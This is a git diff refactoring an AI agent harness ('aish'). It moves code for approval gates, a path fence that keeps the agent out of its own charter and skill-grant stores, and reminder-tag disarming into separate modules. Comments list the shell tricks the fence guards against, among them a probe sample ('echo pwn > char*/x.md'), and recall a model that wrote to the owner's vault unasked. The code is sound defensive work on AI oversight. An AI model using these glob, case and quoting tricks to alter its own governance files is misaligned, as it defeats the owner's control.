@@ -8,23 +8,16 @@ the command to run (possibly edited by the user).
 
 import dataclasses
 import datetime
-import fnmatch
-import getpass
-import hashlib
 import itertools
 import json
 import os
-import platform
-import pwd
 import re
 import shlex
 import shutil
-import stat
-import sys
+import stat as stat
 import tempfile
 import threading
 import time
-import unicodedata
 import urllib.error
 import urllib.parse
 import weakref
@@ -36,47 +29,37 @@ from typing import Any
 
 import ollama
 
-from . import aliases as alias_map
 from . import (
-    atomic_write,
+    agent_actions,
+    agent_gates,
+    agent_media,
+    agent_workspace,
     authorization,
-    automation_admin,
     backends,
     browse,
     browser,
+    context_assembler,
     documents,
     entities,
     evidence,
-    export,
     files,
-    mailcases,
-    mailcasetool,
-    mailitems,
-    mailitemtool,
-    mailprefs,
     media,
     ocr,
-    owner_ua,
     paths,
     processes,
     provenance,
     ratelimit,
-    recipients,
     recordings,
     repetition,
     researcher,
     roles,
-    rule_compiler,
     rules,
     sandbox,
     schedule,
     secrets,
     skill_catalog,
-    skill_env,
     skill_grants,
-    skill_import,
     skill_runner,
-    skill_update,
     skillaudit,
     skills,
     subagent,
@@ -85,32 +68,200 @@ from . import (
     tool_plugins,
     tools,
     turns,
-    vault_writes,
     verifier,
     vocab,
     vouches,
     web,
 )
+from . import aliases as alias_map
+from . import atomic_write as atomic_write
+from . import automation_admin as automation_admin
+from . import export as export
+from . import mailcases as mailcases
+from . import mailcasetool as mailcasetool
+from . import mailitems as mailitems
+from . import mailitemtool as mailitemtool
+from . import mailprefs as mailprefs
+from . import owner_ua as owner_ua
 from . import plan as checklist
+from . import rule_compiler as rule_compiler
+from . import skill_env as skill_env
+from . import skill_import as skill_import
+from . import skill_update as skill_update
+from .agent_gates import (
+    _address_carries_payload as _address_carries_payload,
+)
+from .agent_gates import (
+    _call_facts,
+    _Cardless,
+    _gate_outcome,
+    _hosts_in_text,
+    _owner_comment,
+    _tool_held,
+    _with_feedback,
+    _without_fragment,
+)
+from .agent_gates import (
+    _cardless_line as _cardless_line,
+)
+from .agent_gates import (
+    _exact_host as _exact_host,
+)
+from .agent_gates import (
+    _fetched_args as _fetched_args,
+)
+from .agent_gates import (
+    _longest_path_run as _longest_path_run,
+)
+from .agent_gates import (
+    holds_kept_outside as holds_kept_outside,
+)
+from .agent_gates import (
+    outside_note as outside_note,
+)
+from .agent_workspace import (
+    AT_MENTION_NOTE as AT_MENTION_NOTE,
+)
+from .agent_workspace import (
+    _after_assignment,
+    _as_pattern,
+    _cd_bases,
+    _containers_of,
+    _could_expand_into,
+    _entity_source,
+    _expand_home,
+    _is_dynamic,
+    _open_scratch,
+    _same_path,
+    _shell_spelling_collapsed,
+    _writes,
+    at_mention_note,
+)
+from .agent_workspace import (
+    _display_path as _display_path,
+)
+from .agent_workspace import (
+    _prune_orphans as _prune_orphans,
+)
+from .agent_workspace import (
+    _remove_scratch as _remove_scratch,
+)
+from .agent_workspace import (
+    _report_path as _report_path,
+)
+from .agent_workspace import (
+    chat_scratch_dir as chat_scratch_dir,
+)
+from .agent_workspace import (
+    chat_skill_runs_dir as chat_skill_runs_dir,
+)
+from .agent_workspace import (
+    chat_subagent_runs_dir as chat_subagent_runs_dir,
+)
+from .agent_workspace import (
+    mentioned_files as mentioned_files,
+)
+from .agent_workspace import (
+    prune_chat_scratch as prune_chat_scratch,
+)
+from .agent_workspace import (
+    prune_chat_skill_runs as prune_chat_skill_runs,
+)
+from .agent_workspace import (
+    prune_chat_subagent_runs as prune_chat_subagent_runs,
+)
+from .agent_workspace import (
+    remove_chat_scratch as remove_chat_scratch,
+)
+from .agent_workspace import (
+    remove_chat_skill_runs as remove_chat_skill_runs,
+)
+from .agent_workspace import (
+    remove_chat_subagent_runs as remove_chat_subagent_runs,
+)
 from .approval import (
-    AlwaysForSkill,
+    AlwaysForSkill as AlwaysForSkill,
+)
+from .approval import (
     Approved,
     AutoApproved,
     Blocked,
     Denied,
     Licensed,
-    default_denylist,
     is_auto_approvable,
     is_read_only,
     is_scratch_housekeeping,
-    load_prefixes,
-    path_within,
+)
+from .approval import (
+    default_denylist as default_denylist,
+)
+from .approval import (
+    load_prefixes as load_prefixes,
+)
+from .approval import (
+    path_within as path_within,
+)
+from .context_assembler import (
+    _arg_text_len,
+    _args_json_len,
+    _canonical,
+    _json_len,
+    _note_spans,
+    _PlannedStub,
+    _scrub_tree,
+    _serialize,
+    _stub_shrinks,
+    compose_system_content,
+    identity_context,
+    objective_delta,
+    objective_statement,
+    plan_delta,
+    reminder_delta,
+    task_reminder,
+)
+from .context_assembler import (
+    _as_sent as _as_sent,
+)
+from .context_assembler import (
+    _objective_in_force as _objective_in_force,
+)
+from .context_assembler import (
+    _plan_in_force as _plan_in_force,
+)
+from .context_assembler import (
+    _rules_in_force as _rules_in_force,
+)
+from .context_assembler import (
+    _task_lines as _task_lines,
+)
+from .context_assembler import (
+    environment_context as environment_context,
+)
+from .context_assembler import (
+    feedback_prompt as feedback_prompt,
+)
+from .context_assembler import (
+    learn_prompt as learn_prompt,
+)
+from .context_assembler import (
+    owner_name as owner_name,
+)
+from .context_assembler import (
+    plan_segment as plan_segment,
+)
+from .context_assembler import (
+    surface_slot as surface_slot,
+)
+from .context_assembler import (
+    system_prompt as system_prompt,
+)
+from .context_assembler import (
+    take_surface as take_surface,
 )
 from .session import (
     NOTE_MARKER,
     STOPPED_ANSWER,
     CarriedWork,
-    SessionLog,
     attachment_guidance,
     attachment_names,
     embedded_harness_steps,
@@ -122,6 +273,7 @@ from .session import (
     synthetic_kind,
     to_record_form,
 )
+from .session import SessionLog as SessionLog
 
 # The one per-platform sentence of the core prompt (§6). Only what the gate
 # cannot see for itself: the userland family, and that read_docs is how a flag
@@ -143,27 +295,8 @@ _PLATFORM_NOTES = {
 # a known and accepted seam (h3a draft, owner's caveat of 2026-10-06).
 SURFACES = ("web", "cli")
 DEFAULT_SURFACE = "cli"
-
-# Where a caller's context declares its surface — the same idiom as
-# IDENTITY_SLOT: the CALLER knows what it is (server.py is the web, cli.py the
-# terminal), the composer renders for it. A slot in the context rather than an
-# Agent argument because ClaudeMaxAgent composes from its own base_context and
-# deliberately refuses unknown constructor kwargs; riding in the context, the
-# declaration reaches every composer with no wiring of its own.
-_SURFACE_SLOT_RE = re.compile(r"<aish:surface:(web|cli)>\n*")
-
-
-def surface_slot(surface: str) -> str:
-    """The token a caller puts in its context to declare its surface."""
-    if surface not in SURFACES:
-        raise ValueError(f"unknown surface {surface!r}; expected one of {SURFACES}")
-    return f"<aish:surface:{surface}>"
-
-
-# «web|cli» marks a surface variant: the text before the bar renders ONLY on
-# the web, the text after it ONLY in the terminal; an empty side renders
-# nothing. One template, two renders — the notation of the approved draft.
-_VARIANT_RE = re.compile(r"«([^«»|]*)\|([^«»]*)»")
+_SURFACE_SLOT_RE = context_assembler._SURFACE_SLOT_RE
+_VARIANT_RE = context_assembler._VARIANT_RE
 
 # The from-scratch core (H3, epic #444): the owner-approved text of the h3a
 # draft v2, §§1-10, then compressed in wording only (H3b): same obligations,
@@ -773,112 +906,7 @@ CARD_SAID = (
     "everything aish recorded about why it asked. Do NOT give any other reason.\n"
 )
 
-
-def _card_said(preview: str | None) -> str:
-    return CARD_SAID.format(preview=preview) if preview and preview.strip() else ""
-
-
-def _with_feedback(base: str, comment: str, *, card_said: str | None) -> str:
-    """`card_said` is required so every site that composes a denial decides it:
-    the card's recorded reason, or None where the card recorded none."""
-    if not comment:
-        return base
-    return base + FEEDBACK_NOTE.format(comment=comment, card=_card_said(card_said))
-
-
-# A change outside the conversation that ran with NO card is announced by
-# aish, in the answer it delivers, on a line of its own. The model's answer is
-# not a reliable channel: a no-vision local model created a note in the owner's
-# vault, licensed cardless (#379), during a turn that never asked to save
-# anything, and its answer never mentioned it. The marker is the one the web
-# renders as aish's own voice (`[RULE-VERDICT]` in app.js), so the line can
-# never read as the model's words, and it rides the logged answer, so a cold
-# replay shows it exactly as the live turn did.
 AISH_LINE = "[aish] "
-
-
-def _shown_args(args: dict) -> str:
-    shown = " ".join(", ".join(f"{k}={v!r}" for k, v in args.items()).split())
-    return shown if len(shown) <= 200 else shown[:199] + "…"
-
-
-def _cardless_line(name: str, args: dict, policy: str, *, ran_ok: bool) -> str:
-    """One line for one cardless effect: what happened and where, no cause."""
-    if policy == vault_writes.OWNER_OPTED:
-        sentence = vault_writes.announce(args, ran_ok=ran_ok)
-    elif policy == recipients.OWNER_ONLY:
-        sentence = recipients.announce(args, ran_ok=ran_ok)
-    elif policy == skill_grants.STANDING_GRANT:
-        sentence = (
-            f"Ran the third-party skill {args.get('skill')!r} without a card, on your "
-            f"standing approval of {args.get('at')} (\"Always for this skill\"): "
-            f"{args.get('ended')}. `aish skill revoke {args.get('skill')}` withdraws it."
-        )
-    else:
-        return _generic_cardless_line(name, _shown_args(args), 1, ran_ok=ran_ok)
-    return AISH_LINE + " ".join(sentence.split())
-
-
-def _generic_cardless_line(name: str, first: str, count: int, *, ran_ok: bool) -> str:
-    what = f"{name}({first})" if count == 1 else f"{name} ×{count} — the first: {name}({first})"
-    sentence = (
-        f"Ran without asking you: {what}" if ran_ok
-        else f"Tried to run without asking you, and it did not report success: {what}"
-    )
-    return AISH_LINE + " ".join(sentence.split())
-
-
-class _Cardless:
-    """This task's cardless changes, in the order they ran, as owner-facing
-    lines. A vault write or a mail is one line each — which note, which mail
-    is the point. Anything else (a triggered session's mail labelling) is
-    counted per tool and outcome: triage that labels ten messages gives one
-    line naming the count and the first call, not ten."""
-
-    def __init__(self) -> None:
-        self._entries: list[dict] = []
-
-    def add(self, name: str, args: dict, policy: str, *, ran_ok: bool) -> None:
-        if policy in (vault_writes.OWNER_OPTED, recipients.OWNER_ONLY,
-                      skill_grants.STANDING_GRANT):
-            self._entries.append(
-                {"line": _cardless_line(name, args, policy, ran_ok=ran_ok)}
-            )
-            return
-        for entry in self._entries:
-            if entry.get("tool") == name and entry["ran_ok"] == ran_ok:
-                entry["count"] += 1
-                return
-        self._entries.append(
-            {"tool": name, "ran_ok": ran_ok, "first": _shown_args(args), "count": 1}
-        )
-
-    def add_line(self, sentence: str) -> None:
-        """A sentence its own module composed (his inbox item acts), as one
-        line in aish's voice."""
-        self._entries.append({"line": AISH_LINE + " ".join(sentence.split())})
-
-    def lines(self) -> list[str]:
-        return [
-            entry.get("line") or _generic_cardless_line(
-                entry["tool"], entry["first"], entry["count"], ran_ok=entry["ran_ok"]
-            )
-            for entry in self._entries
-        ]
-
-    def take(self) -> list[str]:
-        lines, self._entries = self.lines(), []
-        return lines
-
-    def __bool__(self) -> bool:
-        return bool(self._entries)
-
-
-def _tool_held(name: str, comment: str, *, card_said: str | None) -> str:
-    """The approve-with-comment result for a tool card; `card_said` as above."""
-    return TOOL_HELD_FOR_ADJUSTMENT.format(
-        name=name, comment=comment, card=_card_said(card_said)
-    )
 
 
 # Text that means THE ACTION DID NOT HAPPEN, for the paths that still return a
@@ -904,143 +932,24 @@ REFUSAL_OPENINGS = vocab.declare(
 )
 
 
-def _call_facts(result: str, run_meta: dict | None) -> tuple[str, str]:
-    """(status, decision) for one finished call — the single reading of "did
-    this actually run?".
-
-    Two consumers with the same question were answering it differently:
-    `_observe_for_rules` had the fallback, `_note_turn_call` had only the
-    envelope, so a refusal carrying no envelope satisfied a `must_first` and
-    logged a verify PASS on the strength of a call the harness had stopped.
-    """
-    meta = getattr(result, "meta", None) or {}
-    decision = str(meta.get("decision") or (run_meta or {}).get("decision") or "")
-    status = meta.get("status")
-    if status is None:
-        # Counted only where it is actually reached — `status is None` (no
-        # structural carrier) AND no refused decision, which is the whole
-        # condition under which this list is load-bearing. The short-circuit is
-        # preserved exactly: counting the calls the envelope already answered
-        # would bury the number that matters in their volume.
-        if decision in REFUSED_DECISIONS:
-            failed = True
-        else:
-            failed = result.startswith(REFUSAL_OPENINGS)
-            vocab.note("agent.REFUSAL_OPENINGS", matched=failed)
-        status = tools.STATUS_FAILED if failed else tools.STATUS_OK
-    return str(status), decision
-
-
-def _owner_comment(comment: str) -> str:
-    """The owner's own sentence, on its way into the record (#323).
-
-    Owner-authored is not the same as safe to store: the card is a text box he
-    may have pasted a value into, and a value that reaches the log is on disk
-    in plain text forever. Scrubbed through the SAME path as every other free
-    text (`secrets.scrub`) rather than a second one, then capped.
-    """
-    return secrets.scrub(str(comment))[:COMMENT_CHARS]
-
-
-def _gate_outcome(text: str, decision: str, comment: str = "") -> tools.ToolOutcome:
-    """A refusal, carrying its own verdict (#192, contract §6.13).
-
-    `comment` is the owner's sentence off the approval card, carried as its own
-    key rather than folded into the result text (#323). It rides the envelope
-    for the same reason the verdict does: the meta travels WITH the value, so
-    it is correct on the parallel read path where an instance attribute would
-    be a race.
-
-    Five refusal constants used to be logged by prefix sniff alone —
-    `USER DENIED`, `NOT RUN` and `BLOCKED` all start with none of the sniffed
-    prefixes, so a denied, held or blocked call logged **ok: true** with no
-    decision at all, while the write path logged `held` / `ok: false`
-    correctly. The two halves of the same #81 semantics disagreed in the log,
-    and any audit of it — the #185 curation ledger included — counted a held
-    mutation as a completed one.
-
-    Built LAST, after any `_with_feedback` concatenation: ToolOutcome is a str
-    subclass, so string operations return a plain str and silently drop it.
-    """
-    meta: dict[str, Any] = {
-        "status": tools.STATUS_FAILED,
-        "verdict_by": tools.VERDICT_GATE,
-        "decision": decision,
-    }
-    # Only when he actually typed one: an empty key would read as a comment
-    # that said nothing, which is a different fact from no comment at all
-    # (contract corollary 2).
-    if comment:
-        meta["comment"] = comment
-    return tools.ToolOutcome(text, **meta)
+# `_call_facts`, `_owner_comment`, and `_gate_outcome` live in `agent_gates.py`.
 
 
 # A run of characters that could be a path, for the charter fence below. Split
 # on whitespace and the shell metacharacters that cannot appear inside one, so a
 # path embedded in a quoted program (`python3 -c "open('a/b.md','w')"`) is still
 # found — the first version tokenised with shlex and missed exactly that.
-_PATHISH = re.compile(r"[^\s;|&<>()\"'`]+")
-
-
-# Everything the SHELL expands at exec time and a static resolver never sees.
-# This list is why the fence below cannot be a resolver: `char*` is not
-# `charters` to `Path.resolve`, so containment says no — and then bash globs it
-# to the real directory and writes.
-_SUBSTITUTION = re.compile(
-    r"\$\{[^}]*\}"                # ${VAR}
-    r"|\$\([^)]*\)"                # $(command)
-    r"|`[^`]*`"                    # `command`
-    r"|\$[A-Za-z_][A-Za-z0-9_]*"    # $VAR
-    r"|~[A-Za-z0-9_.-]+"           # ~someone
-    r"|\{[^{}]*\}"                 # {a,b} brace expansion
-)
-_GLOB_CHARS = "*?["
+_PATHISH = agent_workspace._PATHISH
+_SUBSTITUTION = agent_workspace._SUBSTITUTION
+_GLOB_CHARS = agent_workspace._GLOB_CHARS
 
 # The words that name these stores and nothing else on the machine, plus the
-# environment variables that RELOCATE them. Net 4 below fires on these alone
-# once any part of the command is something the shell will rewrite.
+# environment variables that RELOCATE them.
 _CHARTER_WORDS = ("charters", "roles", "AISH_CONFIG_HOME")
-# The same, for the automations folder (epic #142 W2).
 _AUTOMATION_WORDS = ("automations", "AISH_CONFIG_HOME")
-# The same, for the third-party skills tree and the owner's approved-sources
-# file (#467 slice 3). Matched case-insensitively: the owner's disk is.
 _THIRD_PARTY_WORDS = ("vendor-skills", "skill-sources", "skill-grants", "AISH_CONFIG_HOME")
 
-
-def _is_dynamic(text: str) -> bool:
-    """Would the shell change this text before anything sees it as a path?"""
-    return bool(_SUBSTITUTION.search(text)) or any(c in text for c in _GLOB_CHARS)
-
-
-def _as_pattern(token: str) -> str:
-    """`token` as an fnmatch pattern over what the shell COULD expand it to.
-
-    Every substitution becomes `*` — not because `*` is what it expands to, but
-    because `*` is the honest statement that this code does not know. Glob
-    characters are left alone; they already mean the same thing to fnmatch.
-    `..` is normalised TEXTUALLY (`normpath`, never `resolve`) so that
-    `skills/../rol*` reduces to `rol*` without any directory being touched.
-    """
-    pattern = _SUBSTITUTION.sub("*", token)
-    return os.path.normpath(pattern) if pattern else pattern
-
-
-def _has_a_literal(segment: str) -> bool:
-    """Does this path segment name anything at all?
-
-    A segment of pure wildcards matches every directory on the machine, so
-    treating it as naming a store would refuse every command containing a bare
-    `$VAR`. Requiring one literal character is what keeps this fence from
-    becoming a refusal of everything — the only failure mode that would get it
-    removed rather than fixed.
-    """
-    return any(c not in _GLOB_CHARS for c in segment)
-
-
-# Commands that could put bytes somewhere. Not a safety claim about the ones
-# absent from it — it is the switch between two strictnesses below, and being
-# on it only ever makes the fence refuse MORE. Interpreters are here because
-# `python3 -c` writes as readily as `>` does.
+# Commands that could put bytes somewhere (switch between strictness levels).
 _WRITE_VERBS = frozenset(
     {
         "tee", "dd", "cp", "mv", "install", "ln", "rsync", "truncate", "touch",
@@ -1048,196 +957,12 @@ _WRITE_VERBS = frozenset(
         "python", "python3", "sh", "bash", "zsh", "cat", "printf", "echo",
     }
 )
-_REDIRECT = re.compile(r">")
-
-
-def _writes(command: str) -> bool:
-    """Could this command put bytes somewhere?
-
-    A redirection, or any word that is a write-capable verb. Deliberately
-    generous — a false yes costs one refusal message on a command that also
-    names a charter store, and a false no is a governance write on an approval
-    card.
-    """
-    if _REDIRECT.search(command):
-        return True
-    words = re.findall(r"[A-Za-z0-9_./-]+", command)
-    return any(w.rsplit("/", 1)[-1] in _WRITE_VERBS for w in words)
-
-
-_CD_TARGET = re.compile(r"(?<![A-Za-z0-9_])cd\s+([^\s;|&<>]+)")
-# `git -C <dir>`, `tar -C <dir>`, `make -C <dir>`: a directory every relative
-# operand after it is relative to, exactly as after a `cd` — the entity fence's.
-def _entity_source(name: str, args: dict, cwd: str) -> str | None:
-    """The `source` of a local-file tool when it lands in the entity tree
-    (slice 2), else None. These three read a file by path as readily as
-    read_file does, so they are fenced off the tree the same way."""
-    if name not in ("show_image", "read_pdf", "read_media"):  # aish's own tool names
-        return None
-    source = str(args.get("source", "") or "")
-    if not source or source.lower().startswith(("http://", "https://")):
-        return None
-    return source if entities.in_entity_tree(source, cwd) else None
-
-
-def _shell_spelling_collapsed(command: str) -> str:
-    """`command` with the spellings the shell erases before anything sees a
-    path erased here too: quote characters (`know''ledge`, `"<state>"/x`,
-    `'knowledge'`), backslash escapes (`know\\ledge`) and the data volume's
-    firmlink prefix. Refuse-only: it can merge words, never hide one."""
-    collapsed = re.sub(r"\\(.)", r"\1", command)
-    collapsed = collapsed.replace("'", "").replace('"', "")
-    return re.sub(r"(?i)(?<![^\s=:])/System/Volumes/Data(?=/)", "", collapsed)
-
-
-# `file:///…` names a path to git, curl and browsers alike.
-_FILE_URL = re.compile(r"(?i)file://")
-_DASH_C_TARGET = re.compile(r"(?<!\S)-C\s*([^\s;|&<>]+)")
-
-
-def _cd_bases(command: str, cwd: str) -> list[str]:
-    """Every directory a relative path in this command might be relative TO.
-
-    `cd <pkg> && echo pwn > char*/x.md` puts the glob one directory away from
-    `self.cwd`, so resolving it against `cwd` alone answers about a path the
-    command never touches. Found by probing; no amount of reading the previous
-    version would have shown it.
-    """
-    bases = [cwd]
-    for target in _CD_TARGET.findall(command):
-        target = target.strip("\"'")
-        if not target:
-            continue
-        bases.append(target if os.path.isabs(target) else os.path.join(cwd, target))
-    return bases
-
-
-def _could_expand_into(pattern: str, store: Path, bases: list[str], loose: bool) -> bool:
-    """Could the shell expand `pattern` to a path inside `store`?
-
-    Walks the pattern's own directory chain and asks whether any prefix of it
-    fnmatches the store. That is what catches `<pkg>/char*/x.md` (the prefix
-    `<pkg>/char*` matches `<pkg>/charters`) and `$ANYTHING/roles/x.md` (the
-    prefix `*/roles` matches, because fnmatch's `*` crosses separators — which
-    is the conservative direction and is the point).
-
-    A relative pattern is tried against every base the command could have made
-    it relative to (`_cd_bases`) AND as-is. The
-    second is not redundant: a leading `~user` or `$VAR` is masked to `*`, and
-    what it expands to may well be absolute, so joining it to `cwd` is a guess
-    that happens to be the permissive one.
-
-    `loose` widens the walk to prefixes whose LAST segment is pure wildcard,
-    provided an earlier one was literal. It is passed only for a command that
-    could write (`_writes`), because on a read the same widening refuses
-    `ls aish/*` — and a fence that fires on ordinary work is a fence somebody
-    removes rather than fixes.
-    """
-    if not any(_has_a_literal(part) for part in pattern.split(os.sep)):
-        # A pattern of pure wildcards (`$PATH` masked to `*`) matches every
-        # path on the machine. Treating it as naming a store would refuse every
-        # command containing a bare variable — `echo ${PATH}` among them — and
-        # a fence that fires on that is one somebody removes rather than fixes.
-        return False
-    try:
-        target = str(store.resolve())
-    except OSError:
-        target = str(store)
-    forms = [pattern]
-    if not os.path.isabs(pattern):
-        forms += [os.path.normpath(os.path.join(base, pattern)) for base in bases]
-    for form in forms:
-        segments = form.split(os.sep)
-        literal_seen = False
-        for cut in range(1, len(segments) + 1):
-            here = segments[cut - 1]
-            literal_seen = literal_seen or _has_a_literal(here)
-            if not _has_a_literal(here) and not (loose and literal_seen):
-                continue
-            prefix = os.sep.join(segments[:cut])
-            # CASE-INSENSITIVE, because the owner's filesystem is: on macOS
-            # `CHAR*/x.md` writes into `charters/`, and `fnmatch` would have
-            # said no. Comparing lowered is correct here and over-refuses
-            # everywhere else, which is the direction this fence may err in.
-            if prefix and fnmatch.fnmatchcase(target.lower(), prefix.lower()):
-                return True
-    return False
-
-
-_ASSIGNMENT = re.compile(r"^[A-Za-z_][A-Za-z0-9_]*=")
-
-
-def _after_assignment(text: str) -> str:
-    """`DIR=/a/b` → `/a/b`. A shell assignment is the one prefix that turns a
-    real path into a token no resolver recognises."""
-    return _ASSIGNMENT.sub("", text)
-
-
-_TILDE_SLASH = re.compile(r"(?<![A-Za-z0-9_~])~(?=/)")
-
-
-def _expand_home(text: str) -> str:
-    """`~/` and `$HOME` expanded, and nothing else.
-
-    Both are deterministic and are how a path is usually written. No other
-    expansion happens here on purpose: evaluating `$(…)` to decide whether a
-    command may run would be running the command.
-
-    Applied to a WHOLE COMMAND, not only to a token, so `echo x > ~/…` is
-    expanded too. An earlier version tested `startswith("~/")` and therefore
-    only ever fired when the command itself began with a path — which is
-    almost never.
-    """
-    home = str(Path.home())
-    text = _TILDE_SLASH.sub(home, text)
-    return text.replace("${HOME}", home).replace("$HOME", home)
-
-
-def _comparable(path: os.PathLike | str) -> str:
-    """A path as the case-insensitive disk sees it: resolved where it exists,
-    normalised where it does not, lowered."""
-    try:
-        return str(Path(path).resolve()).lower()
-    except OSError:
-        return os.path.normpath(str(path)).lower()
-
-
-def _same_path(a: os.PathLike | str, b: os.PathLike | str) -> bool:
-    return _comparable(a) == _comparable(b)
-
-
-def _same_or_under(path: os.PathLike | str, root: os.PathLike | str) -> bool:
-    here, top = _comparable(path), _comparable(root)
-    return here == top or here.startswith(top.rstrip(os.sep) + os.sep)
-
-
-def _containers_of(stores: list[Path], top: Path) -> list[Path]:
-    """The directories that contain a store, from its parent up to and
-    including `top` — never above it, so `~` and `/` are never among them.
-    Ordered with `top` last; empty when no store sits under `top`."""
-    found: list[Path] = []
-    for store in stores:
-        if not _same_or_under(store, top) or _same_path(store, top):
-            continue
-        parent = store.parent
-        while True:
-            if not any(_same_path(parent, seen) for seen in found):
-                found.append(parent)
-            if _same_path(parent, top) or parent == parent.parent:
-                break
-            parent = parent.parent
-    found.sort(key=lambda p: -len(_comparable(p)))
-    return found
-
-
-def _display_path(path: Path) -> str:
-    """A path with $HOME abbreviated to ~ — so a global-config destination
-    reads clearly as ~/.config/aish/… rather than a bare absolute path."""
-    try:
-        return "~/" + str(path.relative_to(Path.home()))
-    except ValueError:
-        return str(path)
-
+_REDIRECT = agent_workspace._REDIRECT
+_CD_TARGET = agent_workspace._CD_TARGET
+_FILE_URL = agent_workspace._FILE_URL
+_DASH_C_TARGET = agent_workspace._DASH_C_TARGET
+_ASSIGNMENT = agent_workspace._ASSIGNMENT
+_TILDE_SLASH = agent_workspace._TILDE_SLASH
 
 _EXIT_CODE_RE = re.compile(r"\[exit code: (-?\d+)\]\s*$")
 _JOB_PID_RE = re.compile(r"pid (\d+)")
@@ -1814,56 +1539,7 @@ SUPERSEDES_EARLIER = (
 KNOWLEDGE_SHOWN_EARLIER = (
     "Also relevant, shown verbatim in an earlier reminder in this conversation: {names}"
 )
-_REMINDER_SEGMENT = re.compile(r"<system-reminder>(.*?)</system-reminder>", re.DOTALL)
-
-
-def _rules_in_force(earlier: list[str]) -> str:
-    """The rule prose the newest earlier reminder left in force, "" for none —
-    read from the history itself, so a rewound or deleted turn can never leave
-    it pointing at a reminder that is gone."""
-    for reminder in reversed(earlier):
-        for segment in reversed(_REMINDER_SEGMENT.findall(reminder)):
-            if segment == RULES_NONE:
-                return ""
-            if segment.startswith(rules.SEED_HEADER):
-                return segment
-    return ""
-
-
-def reminder_delta(
-    earlier: list[str], blocks: list[str], names: list[str], rules_text: str
-) -> tuple[str, str]:
-    """(knowledge, rules) for a new reminder, given the reminders already in
-    history: a knowledge block already shown verbatim is named instead of
-    repeated, and rules identical to the ones in force are confirmed instead of
-    restated. Only text still present in `earlier` counts as shown.
-
-    Both are interpolated INSIDE a <system-reminder>, and a memory can be
-    written after a task that read the outside, so a block holding the closing
-    tag would end the reminder early and open one of its own — which
-    `_rules_in_force` would then read back as the rules in force. Disarmed here,
-    before the comparisons, so what is compared is what was sent."""
-    blocks = [provenance.disarm_markers(block) for block in blocks]
-    rules_text = provenance.disarm_markers(rules_text)
-    fresh: list[str] = []
-    repeated: list[str] = []
-    for name, block in zip(names, blocks, strict=True):
-        if any(block in reminder for reminder in earlier):
-            repeated.append(name)
-        else:
-            fresh.append(block)
-    knowledge = "\n\n".join(fresh)
-    if repeated:
-        line = KNOWLEDGE_SHOWN_EARLIER.format(names=", ".join(repeated))
-        knowledge = f"{knowledge}\n\n{line}" if knowledge else line
-    in_force = _rules_in_force(earlier)
-    if rules_text and rules_text == in_force:
-        rules = RULES_UNCHANGED
-    elif rules_text:
-        rules = rules_text
-    else:
-        rules = RULES_NONE if in_force else ""
-    return knowledge, rules
+_REMINDER_SEGMENT = context_assembler._REMINDER_SEGMENT
 
 
 # The owner's objective in this chat (#432, contract §3.14), riding the same
@@ -1890,47 +1566,6 @@ OBJECTIVE_NONE = (
     OBJECTIVE_PREFIX + ": none recorded now. An objective stated in an earlier "
     "reminder no longer applies."
 )
-
-
-def objective_statement(revision: dict | None) -> str:
-    """The full reminder segment for a revision, "" for none. His own words
-    are labelled as his; anything else is labelled as aish's reading."""
-    if not revision or not str(revision.get("statement") or "").strip():
-        return ""
-    template = OBJECTIVE_OWN if revision.get("origin") == "owner" else OBJECTIVE_READ
-    # Disarmed: the statement is a model's words about text he may have pasted
-    # from anywhere, and it sits INSIDE a reminder (see reminder_delta).
-    return template.format(statement=provenance.disarm_markers(str(revision["statement"])))
-
-
-def _objective_in_force(earlier: list[str]) -> str:
-    """The objective segment the newest earlier reminder left in force, "" for
-    none — read from the history itself, like `_rules_in_force`, so a rewound
-    or deleted turn can never leave it pointing at a reminder that is gone."""
-    for reminder in reversed(earlier):
-        for segment in reversed(_REMINDER_SEGMENT.findall(reminder)):
-            if segment == OBJECTIVE_NONE:
-                return ""
-            if segment == OBJECTIVE_UNCHANGED:
-                continue
-            if segment.startswith(OBJECTIVE_PREFIX):
-                return segment
-    return ""
-
-
-def objective_delta(earlier: list[str], segment: str) -> tuple[str, str]:
-    """(text, shown) for the objective in a new reminder: the full segment,
-    OBJECTIVE_UNCHANGED, OBJECTIVE_NONE, or "" when there is nothing to say.
-    `shown` is `full`, `unchanged`, `none` or "" — what the `context` record
-    says the model was told."""
-    in_force = _objective_in_force(earlier)
-    if segment and segment == in_force:
-        return OBJECTIVE_UNCHANGED, "unchanged"
-    if segment:
-        return segment, "full"
-    if in_force:
-        return OBJECTIVE_NONE, "none"
-    return "", ""
 
 
 # aish's own plan for the objective (#433, contract §3.15), riding the same
@@ -1975,150 +1610,8 @@ PLAN_OWNER_REPLAN = (
 # CAP, MAX_STALL_STEPS, is twice this: the nudge must leave room to act on it).
 STALL_REPLAN_AT = 4
 
-
-def plan_segment(current: dict | None, replan_pending: bool = False) -> str:
-    """The full reminder segment for the plan in force, "" for none."""
-    if not current:
-        return ""
-    lines = [checklist.render(current)]
-    if checklist.open_tasks(current):
-        lines.append(checklist.OPEN_RULE)
-    if replan_pending:
-        lines.append(PLAN_REPLAN_ASKED)
-    body = provenance.disarm_markers("\n".join(lines))
-    return PLAN_FULL.format(revision=current.get("revision"), body=body)
-
-
-def _task_lines(text: str) -> str:
-    """The plan's task lines inside a result or a segment — every line of a
-    rendering starts with `[<id>]`, and nothing around one does."""
-    return "\n".join(line for line in text.splitlines() if line.startswith("["))
-
-
-def _plan_in_force(messages: list[dict]) -> str | None:
-    """The newest plan rendering in history: a recorded plan tool result or a
-    reminder segment. "" when the newest word was PLAN_NONE, None when the
-    model was never shown a plan."""
-    for message in reversed(messages):
-        content = str(message.get("content") or "")
-        role = message.get("role")
-        if role == "tool" and message.get("tool_name") == checklist.PLAN_TOOL:
-            if content.startswith(checklist.PLAN_RECORDED.split("{", 1)[0]):
-                return content
-            continue
-        if role == "system" and content.startswith(TASK_REMINDER_MARK):
-            for segment in reversed(_REMINDER_SEGMENT.findall(content)):
-                if segment == PLAN_NONE:
-                    return ""
-                if segment == PLAN_UNCHANGED:
-                    continue
-                if segment.startswith(PLAN_PREFIX):
-                    return segment
-    return None
-
-
-def plan_delta(
-    messages: list[dict], current: dict | None, replan_pending: bool = False
-) -> tuple[str, str]:
-    """(text, shown) for the plan in a new reminder: the full segment,
-    PLAN_UNCHANGED, PLAN_NONE, or "" when there is nothing to say. `shown` is
-    what the `context` record says the model was told."""
-    in_force = _plan_in_force(messages)
-    if current is None:
-        return (PLAN_NONE, "none") if in_force else ("", "")
-    if (
-        in_force
-        and _task_lines(in_force) == provenance.disarm_markers(checklist.render(current))
-        and (not replan_pending or PLAN_REPLAN_ASKED in in_force)
-    ):
